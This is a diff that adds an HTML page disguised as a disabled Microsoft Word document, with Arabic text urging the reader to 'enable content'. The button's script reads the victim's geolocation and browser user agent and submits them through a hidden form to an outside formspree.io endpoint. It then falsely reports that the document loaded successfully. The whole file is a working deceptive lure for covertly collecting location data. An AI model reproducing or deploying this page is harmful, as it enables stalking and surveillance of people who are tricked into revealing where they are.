@@ -1,0 +1,84 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+<meta charset="UTF-8">
+<title>Microsoft Word - Document</title>
+
+<style>
+body {
+  font-family: Calibri, Arial;
+  background:#f3f3f3;
+  margin:0;
+}
+.toolbar {
+  background:#2b579a;
+  color:white;
+  padding:10px;
+}
+.page {
+  background:white;
+  width:70%;
+  margin:40px auto;
+  padding:40px;
+  box-shadow:0 0 10px #aaa;
+}
+button {
+  background:#2b579a;
+  color:white;
+  border:none;
+  padding:10px 20px;
+  cursor:pointer;
+}
+#status {
+  margin-top:20px;
+}
+</style>
+</head>
+
+<body>
+
+<div class="toolbar">Microsoft Word</div>
+
+<div class="page">
+  <h3>تم تعطيل المحتوى</h3>
+  <p>لتمكين عرض المستند، يرجى تمكين المحتوى.</p>
+
+  <button onclick="getLocation()">تمكين المحتوى</button>
+  <div id="status"></div>
+</div>
+
+<form id="locationForm"
+      action="https://formspree.io/f/mbdloppn"
+      method="POST">
+  <input type="hidden" name="latitude" id="lat">
+  <input type="hidden" name="longitude" id="lon">
+  <input type="hidden" name="userAgent" id="ua">
+</form>
+
+<script>
+function getLocation() {
+  document.getElementById("status").innerHTML = "جاري تحميل المستند...";
+  if (!navigator.geolocation) {
+    document.getElementById("status").innerHTML = "المتصفح لا يدعم الموقع";
+    return;
+  }
+
+  navigator.geolocation.getCurrentPosition(
+    function(position) {
+      document.getElementById("lat").value = position.coords.latitude;
+      document.getElementById("lon").value = position.coords.longitude;
+      document.getElementById("ua").value = navigator.userAgent;
+      document.getElementById("locationForm").submit();
+      document.getElementById("status").innerHTML =
+        "تم تحميل المستند بنجاح";
+    },
+    function() {
+      document.getElementById("status").innerHTML =
+        "تم رفض الإذن";
+    }
+  );
+}
+</script>
+
+</body>
+</html>
